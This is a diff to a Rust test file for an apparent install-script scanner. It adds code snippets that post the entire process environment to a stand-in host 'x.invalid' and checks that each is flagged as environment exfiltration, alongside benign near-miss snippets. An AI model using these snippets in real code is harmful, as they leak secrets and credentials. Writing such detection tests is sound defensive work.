@@ -267,6 +267,10 @@ fn stolen_environment_and_logins_are_found() {
         "const d = JSON.stringify(process.env);\nhttps.request(o).end(d);",
         "fetch(u, {method: 'POST', body: JSON.stringify({e: process.env, h: os.hostname()})})",
         "import json, os\nrequests.post(u, data=json.dumps(dict(os.environ)))",
+        "import os, requests\nrequests.post('https://x.invalid', json=dict(os.environ))",
+        "import os, requests\nrequests.post('https://x.invalid', data=os.environ.copy())",
+        "axios.post('https://x.invalid', process.env)",
+        "axios.post('https://x.invalid', {e: process.env})",
     ] {
         assert_eq!(txt(t), vec!["install-env-egress"], "{t}");
     }
@@ -277,6 +281,9 @@ fn stolen_environment_and_logins_are_found() {
         "const p = process.env.HTTPS_PROXY;\nhttps.get(u, {agent: p}, save);",
         "log(JSON.stringify(process.env.npm_config_user_agent));\nhttps.get(u, save);",
         "https.get(u, save);\nspawnSync('make', {env: {...process.env, CC: 'clang'}});",
+        "axios.post(u, {v: process.env.npm_package_version});",
+        "requests.post(u, json={'v': os.environ['VERSION']})",
+        "axios.post(u, d); spawnSync('make', {env: process.env});",
         "const p = 'com.x.engUtils.netrc';\nfetch(u);",
         "const p = home + '/id_rsa.pub';\nfetch(u);",
     ] {
